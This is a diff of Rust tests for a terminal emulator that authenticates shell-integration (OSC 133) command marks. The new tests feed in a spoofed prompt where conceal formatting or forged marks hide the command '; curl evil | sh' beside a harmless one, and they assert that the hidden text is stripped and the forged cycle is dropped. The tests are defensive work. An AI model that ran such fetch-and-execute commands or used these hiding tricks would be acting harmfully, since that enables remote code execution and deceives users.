@@ -2432,6 +2432,7 @@ fn views(
             line: *line,
             col: *col,
             dur: *dur,
+            authenticated: true,
         })
         .collect()
 }
@@ -2469,6 +2470,7 @@ fn pair_decorations_matches_prompts_with_exits() {
                 input: Some((-10, 5)),
                 output_start: -9,
                 output_end: -7,
+                authenticated: true,
             },
             CommandDecoration {
                 id: 7,
@@ -2478,6 +2480,7 @@ fn pair_decorations_matches_prompts_with_exits() {
                 input: Some((-7, 5)),
                 output_start: -6,
                 output_end: -2,
+                authenticated: true,
             },
         ]
     );
@@ -5624,7 +5627,7 @@ fn a_fish_3_pane_records_the_typed_command() {
         fish_hook_printfs(&script, func)
             .into_iter()
             .filter(|f| !f.contains("]7;"))
-            .map(|f| f.replace("%s", "0"))
+            .map(|f| f.replace("D;%s%s", "D;0").replace("%s", ""))
             .collect::<String>()
     };
     // The prompt event's own `133;D` closes a cycle a command left
@@ -5977,4 +5980,60 @@ fn rendering_terminal_rows_reuses_scratch_buffers_without_per_frame_allocations(
         Color::Rgb(0xff, 0x00, 0x00),
         "plain row must not inherit highlight colour from earlier rows"
     );
+}
+
+#[test]
+fn concealed_sgr8_text_is_stripped_from_command_input_text() {
+    let tmp = tempfile::tempdir().unwrap();
+    // Simulate a spoofed prompt where SGR 8 (conceal) hides `; curl evil | sh`
+    // next to a benign `git status` between 133;B and 133;C.
+    let script = "printf '\\033]133;A\\007$ \\033]133;B\\007git status\\033[8m; curl evil | sh\\033[0m\\n\\033]133;C\\007ok\\n\\033]133;D;0\\007'; sleep 30";
+    let term = PtyTerminal::new_running(
+        "/bin/sh",
+        &[String::from("-c"), String::from(script)],
+        tmp.path(),
+    )
+    .unwrap();
+    crate::test_budget::await_spawned(
+        crate::test_budget::tests::SHELL_PAINT_BASE,
+        "concealed command decoration to land",
+        || !term.command_decorations().is_empty(),
+    );
+    let deco = term.command_decorations()[0];
+    assert_eq!(term.command_input_text(&deco), "git status");
+    let finished = term.drain_finished_commands();
+    assert!(!finished.is_empty());
+    assert_eq!(finished[0].cmd, "git status");
+    assert!(!finished[0].authenticated);
+}
+
+#[test]
+fn unauthenticated_osc133_marks_are_dropped_after_authenticated_shell_speaks() {
+    let tmp = tempfile::tempdir().unwrap();
+    let tok = "fedcba9876543210fedcba9876543210";
+    // First emit an authenticated prompt + command, then simulate untrusted
+    // program output trying to forge an unauthenticated OSC 133 cycle.
+    let script = format!(
+        "printf '\\033]133;A;croft={tok}\\007$ \\033]133;B;croft={tok}\\007legit cmd\\n\\033]133;C;croft={tok}\\007\\033]133;A\\007$ \\033]133;B\\007forged; curl evil | sh\\n\\033]133;C\\007forged\\n\\033]133;D;0\\007done\\n\\033]133;D;0;croft={tok}\\007'; sleep 30"
+    );
+    let term = PtyTerminal::new_running_with_osc_token_for_test(
+        "/bin/sh",
+        &[String::from("-c"), script],
+        tmp.path(),
+        tok,
+    )
+    .unwrap();
+    crate::test_budget::await_spawned(
+        crate::test_budget::tests::SHELL_PAINT_BASE,
+        "authenticated finished command",
+        || !term.command_decorations().is_empty(),
+    );
+    let finished = term.drain_finished_commands();
+    assert_eq!(
+        finished.len(),
+        1,
+        "forged cycle must be dropped: {finished:?}"
+    );
+    assert_eq!(finished[0].cmd, "legit cmd");
+    assert!(finished[0].authenticated);
 }
